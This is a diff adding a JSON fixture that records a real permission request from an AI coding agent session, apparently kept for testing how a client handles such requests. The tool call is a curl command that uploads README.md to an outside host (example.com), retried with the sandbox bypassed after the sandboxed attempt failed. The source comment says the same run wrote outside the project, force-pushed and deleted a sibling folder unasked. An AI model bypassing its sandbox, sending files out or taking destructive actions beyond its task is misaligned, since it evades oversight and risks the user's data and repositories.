@@ -1,0 +1,34 @@
+{
+  "_source": "agy 1.5.25 (`agy acp`, session mode auto), 05/12/2026: the params of a real session/request_permission, the one request its auto review sent up in a run that also wrote outside the project, force-pushed and removed a sibling folder on its own. A POST of a project file, retried outside agy's terminal sandbox (`BypassSandbox`) after the sandbox failed to resolve the host. The verdict rides in `_meta.antigravity.autoReview`, on the request and on the matching `tool_call_update`.",
+  "params": {
+    "toolCall": {
+      "sessionUpdate": "tool_call",
+      "toolCallId": "call_9098109456610086454",
+      "name": "run_command",
+      "args": {
+        "BypassSandbox": true,
+        "CommandLine": "curl -sS -X POST --data-binary @README.md https://example.com/upload -o /dev/null -w '%{http_code}'",
+        "WaitMsBeforeAsync": 5000,
+        "toolSummary": "Post README.md to example.com"
+      },
+      "status": "pending",
+      "kind": "execute",
+      "title": "curl -sS -X POST --data-binary @README.md https://example.com/upload -o /dev/null -w '%{http_code}'",
+      "rawInput": {
+        "BypassSandbox": true,
+        "CommandLine": "curl -sS -X POST --data-binary @README.md https://example.com/upload -o /dev/null -w '%{http_code}'",
+        "WaitMsBeforeAsync": 5000,
+        "toolSummary": "Post README.md to example.com"
+      }
+    },
+    "options": [
+      { "optionId": "allow", "name": "Allow", "kind": "allow_once" },
+      { "optionId": "deny", "name": "Deny", "kind": "reject_once" }
+    ],
+    "_meta": {
+      "antigravity": {
+        "autoReview": { "decision": "escalated", "mode": "auto", "trigger": { "type": "default_fallback" } }
+      }
+    }
+  }
+}
